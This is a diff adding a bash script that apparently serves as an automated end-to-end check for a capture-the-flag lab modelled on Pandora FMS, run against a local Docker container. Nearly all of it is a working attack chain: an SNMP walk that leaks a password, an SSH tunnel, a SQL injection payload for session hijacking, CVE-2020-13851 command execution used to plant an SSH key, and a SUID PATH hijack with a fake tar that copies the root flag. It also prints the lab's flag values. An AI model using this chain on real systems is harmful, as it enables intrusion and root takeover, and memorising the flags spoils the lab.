@@ -1,0 +1,87 @@
+#!/usr/bin/env bash
+set -euo pipefail
+container="${1:-pandora-ci}"
+tmp="$(mktemp -d)"
+tunnel_pid=""
+key_comment="pandora-e2e-$$"
+base="http://127.0.0.1:18081/pandora_console"
+cleanup() {
+  if [[ -n "$tunnel_pid" ]]; then kill "$tunnel_pid" 2>/dev/null || true; wait "$tunnel_pid" 2>/dev/null || true; fi
+  docker exec "$container" sh -c "sed -i '/$key_comment/d' /home/matt/.ssh/authorized_keys 2>/dev/null || true" >/dev/null 2>&1 || true
+  docker exec "$container" rm -f /tmp/ttp-pandora-events-rce /tmp/ttp-pandora-path-uid /tmp/ttp-pandora-root-flag /home/matt/bin/tar >/dev/null 2>&1 || true
+  docker exec "$container" rmdir /home/matt/bin >/dev/null 2>&1 || true
+  rm -rf "$tmp"
+}
+trap cleanup EXIT
+
+echo '[1/6] recover Daniel password from SNMP process arguments'
+snmp_output="$(snmpwalk -v2c -c public -On -t 2 -r 2 udp:127.0.0.1:1161 .1.3.6.1.2.1.25.4.2.1.5)"
+daniel_password="$(printf '%s\n' "$snmp_output" | sed -nE 's/.*-u daniel -p ([[:xdigit:]]+).*/\1/p' | head -n 1)"
+test -n "$daniel_password"
+
+echo '[2/6] Daniel SSH tunnel to loopback-only Pandora VHost'
+SSHPASS="$daniel_password" sshpass -e ssh -N \
+  -o PreferredAuthentications=password -o PubkeyAuthentication=no \
+  -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
+  -o ExitOnForwardFailure=yes -L 127.0.0.1:18081:127.0.0.1:80 \
+  -p 12222 daniel@127.0.0.1 >"$tmp/tunnel.log" 2>&1 &
+tunnel_pid=$!
+for attempt in $(seq 1 30); do
+  if curl -fsS -o /dev/null -H 'Host: pandora.panda.ttp' "$base/" 2>/dev/null; then break; fi
+  sleep 1
+done
+curl -fsS -o /dev/null -H 'Host: pandora.panda.ttp' "$base/"
+
+echo '[3/6] vulnerable chart_generator session_id lookup recovers Matt'
+payload="' OR id_session=(SELECT id_session FROM tsessions_php WHERE data LIKE '%matt%' LIMIT 1) LIMIT 1 -- -"
+curl -fsS --max-time 20 -c "$tmp/cookies" -b "$tmp/cookies" --get \
+  -H 'Host: pandora.panda.ttp' --data-urlencode "session_id=$payload" \
+  "$base/include/chart_generator.php" -o "$tmp/chart.html"
+curl -fsS --max-time 20 -b "$tmp/cookies" -H 'Host: pandora.panda.ttp' \
+  "$base/index.php?sec=estado&sec2=operation/agentes/estado_agente" -o "$tmp/matt.html"
+grep -qi 'logout' "$tmp/matt.html"
+
+perform_event() {
+  local command="$1"
+  curl -sS --max-time 20 -b "$tmp/cookies" -c "$tmp/cookies" \
+    -H 'Host: pandora.panda.ttp' -H 'X-Requested-With: XMLHttpRequest' \
+    --data-urlencode 'page=include/ajax/events' \
+    --data-urlencode 'perform_event_response=10000000' \
+    --data-urlencode "target=$command" --data-urlencode 'response_id=1' \
+    "$base/ajax.php" > "$tmp/event-response"
+  ! grep -q 'Error executing response' "$tmp/event-response"
+}
+
+echo '[4/6] original CVE-2020-13851 Events AJAX command executes as Matt'
+perform_event 'touch /tmp/ttp-pandora-events-rce'
+for attempt in $(seq 1 10); do docker exec "$container" test -f /tmp/ttp-pandora-events-rce && break || sleep 1; done
+docker exec "$container" test -f /tmp/ttp-pandora-events-rce
+test "$(docker exec "$container" stat -c '%U:%G' /tmp/ttp-pandora-events-rce)" = 'matt:matt'
+
+echo '[5/6] establish ordinary Matt SSH session from web execution context'
+ssh-keygen -q -t ed25519 -N '' -C "$key_comment" -f "$tmp/matt-key"
+pub="$(cat "$tmp/matt-key.pub")"
+perform_event 'mkdir -p /home/matt/.ssh'
+perform_event 'chmod 0700 /home/matt/.ssh'
+perform_event "echo $pub >> /home/matt/.ssh/authorized_keys"
+perform_event 'chmod 0600 /home/matt/.ssh/authorized_keys'
+ssh_opts=(-o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -i "$tmp/matt-key" -p 12222)
+ssh "${ssh_opts[@]}" matt@127.0.0.1 'test "$(id -un)" = matt; grep -E "^(NoNewPrivs|Seccomp):" /proc/self/status; cat /home/matt/user.txt' > "$tmp/matt-ssh"
+awk '$1=="NoNewPrivs:" && $2=="0" {found=1} END {exit !found}' "$tmp/matt-ssh"
+grep -Fq 'TTP{pandora_matt_742_3f9d0a6c7b2e1d85}' "$tmp/matt-ssh"
+
+echo '[6/6] SUID PATH hijack reads Root Flag from normal SSH context'
+cat > "$tmp/fake-tar" <<'SCRIPT'
+#!/bin/sh
+/usr/bin/id -u > /tmp/ttp-pandora-path-uid
+/bin/cat /root/root.txt > /tmp/ttp-pandora-root-flag
+exec /bin/tar "$@"
+SCRIPT
+fake_tar="$(base64 -w0 "$tmp/fake-tar")"
+ssh "${ssh_opts[@]}" matt@127.0.0.1 \
+  "mkdir -p /home/matt/bin && printf '%s' '$fake_tar' | base64 -d > /home/matt/bin/tar && chmod 0755 /home/matt/bin/tar && PATH=/home/matt/bin:/usr/bin:/bin /usr/bin/pandora_backup" > "$tmp/backup"
+grep -Fq 'Backup successful!' "$tmp/backup"
+test "$(docker exec "$container" cat /tmp/ttp-pandora-path-uid)" = 0
+test "$(docker exec "$container" cat /tmp/ttp-pandora-root-flag)" = 'TTP{pandora_root_742_8a6c1d3e9f2b7054}'
+test "$(docker exec "$container" stat -c '%U:%G' /root/.backup/pandora-backup.tar.gz)" = 'root:matt'
+echo 'PASS: SNMP -> Daniel SSH -> tunnel -> SQLi Matt -> Events RCE -> Matt SSH -> SUID PATH -> Root'
